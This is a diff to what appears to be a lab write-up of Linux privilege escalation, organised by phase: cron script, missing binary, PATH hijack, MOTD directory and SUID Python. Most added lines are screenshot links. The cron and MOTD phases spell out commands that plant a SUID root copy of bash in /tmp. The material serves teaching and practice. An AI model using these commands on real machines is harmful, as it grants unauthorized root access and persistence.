@@ -80,8 +80,50 @@ PHASE 3: World-writable cron script
 
 Before waiting 5 min:
 
+<img width="1590" height="590" alt="image" src="https://github.com/user-attachments/assets/9bdfc31e-f4fd-4f2f-9091-cbd9398c0aaa" />
+screenshot shows the echo '#!/bin/bash' > /opt/lab/scripts/rotate.sh
+echo 'cp /bin/bash /tmp/rootshell; chmod u+s /tmp/rootshell' >> /opt/lab/scripts/rotate.sh
+commands.
 
 
 After waiting 5 min:
 
+<img width="1601" height="779" alt="image" src="https://github.com/user-attachments/assets/74d110b5-e5d7-4267-84f0-b75a2f8d69ce" />
 
+
+PHASE 4: Missing Agent/Binary
+Before the Wait
+<img width="1607" height="511" alt="image" src="https://github.com/user-attachments/assets/d6e06841-4324-422e-af68-50bc2de31645" />
+
+
+After the wait:
+<img width="1662" height="650" alt="image" src="https://github.com/user-attachments/assets/ff0de7dd-1c0f-46b0-bb84-2b1f4ed7f612" />
+
+PHASE 5: Path hijack
+<img width="1252" height="780" alt="image" src="https://github.com/user-attachments/assets/5b7a5fb8-9bf9-434b-902a-f8a92b61a81b" />
+
+PHASE 6: World-writable MOTD directory
+Before Disconnect:
+
+<img width="1524" height="543" alt="image" src="https://github.com/user-attachments/assets/ff69ccbf-babc-47a6-a247-45f326e1f32b" />
+
+cat > /etc/update-motd.d/99-lab-pwn <<'EOF'
+#!/bin/bash
+cp /bin/bash /tmp/rootshell
+chmod u+s /tmp/rootshell
+echo "[V6] MOTD payload executed"
+EOF
+chmod +x /etc/update-motd.d/99-lab-pwn
+cat /etc/update-motd.d/99-lab-pwn
+
+After Reconnect:
+<img width="922" height="839" alt="image" src="https://github.com/user-attachments/assets/4d4e6568-e32f-4a3a-877c-6bcbab1b0b30" />
+This screenshot shows the scruipt executed
+
+<img width="971" height="437" alt="image" src="https://github.com/user-attachments/assets/51443d7e-deef-4ea7-b57f-d4eec3ec55dd" />
+This shows id and hostname
+
+
+PHASE 7: SUID Python
+<img width="1452" height="922" alt="image" src="https://github.com/user-attachments/assets/42dd7662-36b2-440d-81f8-ac826d8ebaf7" />
+Python One liner
